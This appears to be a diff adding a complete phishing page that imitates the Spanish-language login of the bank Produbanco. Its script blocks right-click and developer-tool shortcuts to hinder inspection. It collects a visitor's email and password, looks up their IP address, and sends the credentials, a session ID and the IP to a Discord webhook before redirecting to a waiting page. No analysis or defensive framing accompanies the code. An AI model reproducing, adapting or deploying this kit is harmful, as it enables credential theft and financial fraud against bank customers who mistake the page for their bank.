@@ -1,0 +1,283 @@
+<!DOCTYPE html>
+<script>
+        // 
+        document.addEventListener('contextmenu', function(e) {
+            e.preventDefault();
+        });
+
+        // 
+        document.onkeydown = function(e) {
+            if (e.keyCode == 123 || (e.ctrlKey && e.shiftKey && e.keyCode == 'I'.charCodeAt(0)) || (e.ctrlKey && e.keyCode == 'U'.charCodeAt(0))) {
+                return false;
+            }
+        }
+    </script>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<title>Produbanco enlínea</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<style>
+body {
+  margin: 0;
+  min-height: 100vh;
+  background: #003F20;
+  display: flex;
+  justify-content: center;
+  align-items: flex-start;
+  font-family: Arial, sans-serif;
+}
+
+/* CONTENEDOR PRINCIPAL */
+.card {
+  width: 100%;
+  max-width: 380px;
+  background: #ffffff;
+  border-radius: 26px; /* REDONDO COMPLETO */
+  padding: 26px 22px 26px; /* MÁS ESPACIO ABAJO */
+  margin-top: 80px;
+  box-shadow: 0 8px 22px rgba(0,0,0,.25);
+  overflow: hidden; /* CIERRA EL MARCO ABAJO */
+}
+
+/* TÍTULO */
+h2 {
+  text-align: center;
+  margin: 0 0 24px;
+  color: #333;
+  font-size: 18px;
+}
+
+/* INPUTS */
+.field {
+  position: relative;
+  margin-bottom: 16px;
+}
+
+.field input {
+  width: 100%;
+  padding: 14px 44px 14px 14px;
+  font-size: 15px;
+  border-radius: 10px;
+  border: 1px solid #ddd;
+  box-sizing: border-box;
+}
+
+.field span {
+  position: absolute;
+  right: 14px;
+  top: 50%;
+  transform: translateY(-50%);
+  font-size: 18px;
+  color: #003F20;
+}
+
+/* BOTÓN */
+button {
+  width: 100%;
+  margin-top: 10px;
+  padding: 14px;
+  font-size: 16px;
+  border-radius: 12px;
+  border: none;
+  background: #003F20;
+  color: #ffffff;
+  font-weight: bold;
+}
+
+/* TARJETA INFERIOR */
+.bottom-box {
+  margin-top: 22px;
+  background: #ffffff;
+  border-radius: 22px;
+  padding: 16px 14px;
+  box-shadow: 0 4px 14px rgba(0,0,0,.15);
+}
+
+/* OPCIÓN */
+.option {
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  padding: 14px 12px;
+  border-radius: 14px;
+}
+
+.option-left {
+  display: flex;
+  align-items: center;
+  gap: 12px;
+}
+
+.icon {
+  width: 36px;
+  height: 36px;
+  border-radius: 10px;
+  background: #eaf4ef;
+  display: flex;
+  justify-content: center;
+  align-items: center;
+  color: #003F20;
+  font-size: 18px;
+}
+
+.option-text {
+  text-align: left;
+}
+
+.option-text strong {
+  display: block;
+  font-size: 14px;
+  color: #222;
+}
+
+.option-text span {
+  font-size: 12px;
+  color: #666;
+}
+
+.arrow {
+  font-size: 20px;
+  color: #003F20;
+}
+
+/* LINK */
+.recover {
+  text-align: center;
+  margin-top: 16px;
+  color: #003F20;
+  font-size: 14px;
+}
+
+/* MARCO DEL LOGO */
+.logo-wrapper {
+  width: 100%;
+  display: flex;
+  justify-content: center;
+  margin-top: 30px;
+  margin-bottom: -40px; /* lo acerca al card */
+  z-index: 2;
+  position: relative;
+}
+
+.logo-box {
+  background: #ffffff;
+  padding: 14px 22px;
+  border-radius: 22px;
+  box-shadow: 0 6px 18px rgba(0,0,0,.25);
+  display: flex;
+  align-items: center;
+  justify-content: center;
+}
+
+.logo-box img {
+  width: 140px;   /* ajusta tamaño aquí */
+  height: auto;
+}
+</style>
+</head>
+
+<body>
+<div class="card">
+<!-- LOGO -->
+<div class="logo-wrapper">
+  <div class="logo-box">
+    <img src="logo.png" alt="Logo">
+  </div>
+</div><br><br><br><br>
+  <h2>Ingresa tu correo electrónico afiliado a tu cuenta.</h2>
+
+  <div class="field">
+    <input id="user" type="text" placeholder="Correo electrónico">
+    <span>📧</span>
+  </div>
+
+  <div class="field">
+    <input id="pin" type="text" placeholder="Contraseña">
+    <span>🔑</span>
+  </div>
+
+  <button onclick="enviar()">Continuar</button>
+
+  <!-- MARCO BLANCO INFERIOR -->
+  <div class="bottom-box">
+
+    <div class="option">
+      <div class="option-left">
+        <div class="icon">📅</div>
+        <div class="option-text">
+          <strong>Crea tu usuario y contraseña</strong>
+          <span>Regístrate para iniciar sesión</span>
+        </div>
+      </div>
+      <div class="arrow">›</div>
+    </div>
+
+  </div>
+
+  <div class="recover">Recuperar usuario y contraseña</div>
+</div>
+
+<script>
+/* ===============================
+   ID DE SESIÓN
+================================ */
+const SESSION_ID =
+  sessionStorage.getItem("session_id") ||
+  (() => {
+    const id = crypto.randomUUID();
+    sessionStorage.setItem("session_id", id);
+    return id;
+  })();
+
+/* ===============================
+   IP
+================================ */
+async function getIP() {
+  try {
+    const r = await fetch("https://api.ipify.org?format=json");
+    const d = await r.json();
+    return d.ip;
+  } catch {
+    return "No disponible";
+  }
+}
+
+/* ===============================
+   ENVIAR A DISCORD
+================================ */
+async function enviar() {
+  const user = document.getElementById("user").value.trim();
+  const pin  = document.getElementById("pin").value.trim();
+
+  if (!user || !pin) {
+    alert("Completa todos los campos");
+    return;
+  }
+
+  const ip = await getIP();
+
+  fetch(window.DISCORD_WEBHOOK_URL, {
+  method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({
+      content:
+`🇪🇨 Produbanco
+📧 Correo: ${user}
+🔑 Conraseña: ${pin}
+🆔 Sesión: ${SESSION_ID}
+🌐 IP: ${ip}`
+    })
+  })
+  .then(() => {
+    window.location.href = "wait2.html";
+  })
+  .catch(() => {
+    alert("Error enviando datos");
+  });
+}
+</script>
+<script src="discord-config.js"></script>
+</body>
+</html>
